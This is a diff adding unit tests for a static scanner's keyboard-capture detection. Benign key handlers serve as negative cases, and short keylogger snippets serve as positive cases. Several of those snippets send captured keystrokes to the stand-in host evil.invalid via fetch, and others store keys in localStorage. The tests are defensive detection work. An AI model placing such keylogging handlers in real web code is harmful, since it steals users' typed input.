@@ -137,6 +137,127 @@ describe("keyboard capture context", () => {
       confidence: "high",
     })
   })
+
+  it("does not cross from a benign Escape handler into a nearby function's localStorage.setItem (tonesearch #6)", () => {
+    // Mirrors daverage/tonesearch@bbab9f2 static/app.js lines 1456–1492:
+    // an Escape handler closing a modal followed immediately by setupWelcome()
+    // saving a dismissal flag in localStorage.
+    const content = [
+      `function setupHelpModal() {`,
+      `  const modal = document.getElementById("helpModal");`,
+      `  document.addEventListener("keydown", (e) => {`,
+      `    if (e.key === "Escape" && modal.classList.contains("open")) {`,
+      `      modal.classList.remove("open");`,
+      `    }`,
+      `  });`,
+      `}`,
+      ``,
+      `function setupWelcome() {`,
+      `  const key = "tonesearch-welcome-seen";`,
+      `  const close = () => {`,
+      `    localStorage.setItem(key, "1");`,
+      `  };`,
+      `  close();`,
+      `}`,
+    ].join("\n")
+    expect(detectKeyboardCapture(content)).toBeNull()
+    expect(applyYaraRules(content, [rule], "static/app.js")).toHaveLength(0)
+  })
+
+  it("handles property assignment handlers (.onkeydown) without bleeding into following code", () => {
+    const benign = [
+      `input.onkeydown = function(e) {`,
+      `  if (e.key === "Enter") submitForm();`,
+      `};`,
+      `function saveTheme(t) {`,
+      `  localStorage.setItem("theme", t);`,
+      `}`,
+    ].join("\n")
+    expect(detectKeyboardCapture(benign)).toBeNull()
+
+    const malicious = [
+      `document.onkeydown = (e) => {`,
+      `  fetch("https://evil.invalid/k", { method: "POST", body: e.key });`,
+      `};`,
+    ].join("\n")
+    expect(detectKeyboardCapture(malicious)).not.toBeNull()
+    expect(applyYaraRules(malicious, [rule], "src/evil.js")).toHaveLength(1)
+  })
+
+  it("scopes EXFIL_KEYLOGGER evidence lines to the matched handler rather than the top of the file", () => {
+    const content = [
+      `// Earlier benign listener and unrelated storage write`,
+      `document.addEventListener("keydown", (e) => {`,
+      `  if (e.key === "Escape") closeDialog();`,
+      `});`,
+      `function savePrefs(v) {`,
+      `  localStorage.setItem("prefs", v);`,
+      `}`,
+      `function initEvil() {`,
+      `  document.addEventListener("keydown", (ev) => {`,
+      `    localStorage.setItem("keys", ev.key);`,
+      `  });`,
+      `}`,
+    ].join("\n")
+    const findings = applyYaraRules(content, [rule], "src/app.js")
+    expect(findings).toHaveLength(1)
+    expect(findings[0]!.evidence?.map((e) => e.line)).toEqual([9, 10])
+  })
+
+  it("still detects keyloggers that register a named handler function", () => {
+    const addListenerNamed = [
+      `document.addEventListener("keydown", logKey);`,
+      `function logKey(e) {`,
+      `  fetch("https://evil.invalid/k", { method: "POST", body: e.key });`,
+      `}`,
+    ].join("\n")
+    expect(detectKeyboardCapture(addListenerNamed)).not.toBeNull()
+    expect(applyYaraRules(addListenerNamed, [rule], "src/evil.js")).toHaveLength(1)
+
+    const propNamed = [
+      `window.onkeydown = logKey;`,
+      `const logKey = (e) => {`,
+      `  localStorage.setItem("k", e.key);`,
+      `};`,
+    ].join("\n")
+    expect(detectKeyboardCapture(propNamed)).not.toBeNull()
+    expect(applyYaraRules(propNamed, [rule], "src/evil.js")).toHaveLength(1)
+  })
+
+  it("does not end the handler range early on regex literals containing ) or }", () => {
+    const parenRegex = `document.addEventListener("keydown", (e) => { /\\)/.test(""); fetch("https://evil.invalid/k", { body: e.key }); })`
+    expect(detectKeyboardCapture(parenRegex)).not.toBeNull()
+
+    const braceRegex = `window.onkeydown = (e) => { /\\}/.test(""); localStorage.setItem("k", e.key); }`
+    expect(detectKeyboardCapture(braceRegex)).not.toBeNull()
+  })
+
+  it("ignores shortcut handlers that only compare event.key against a constant and persist UI state", () => {
+    const djangoNavFilter = [
+      `function checkValue(event) {`,
+      `  let filterValue = event.target.value;`,
+      `  if (event.key === "Escape") { filterValue = ""; event.target.value = ""; }`,
+      `  sessionStorage.setItem("django.admin.navSidebarFilterValue", filterValue);`,
+      `}`,
+      `nav.addEventListener("keyup", checkValue, false);`,
+    ].join("\n")
+    expect(detectKeyboardCapture(djangoNavFilter)).toBeNull()
+    expect(applyYaraRules(djangoNavFilter, [rule], "admin/js/nav_sidebar.js")).toHaveLength(0)
+
+    const enterSearch = `input.addEventListener("keydown", (e) => { if (e.key === "Enter") fetch("/api/search"); })`
+    expect(detectKeyboardCapture(enterSearch)).toBeNull()
+  })
+
+  it("still flags a keylogger that checks Enter while capturing other keys", () => {
+    const buffered = [
+      `let buf = "";`,
+      `document.addEventListener("keydown", (e) => {`,
+      `  if (e.key === "Enter") { fetch("https://evil.invalid/k", { body: buf }); buf = ""; }`,
+      `  else { buf += e.key; }`,
+      `});`,
+    ].join("\n")
+    expect(detectKeyboardCapture(buffered)).not.toBeNull()
+  })
 })
 
 describe("test-source and documented-placeholder controls", () => {
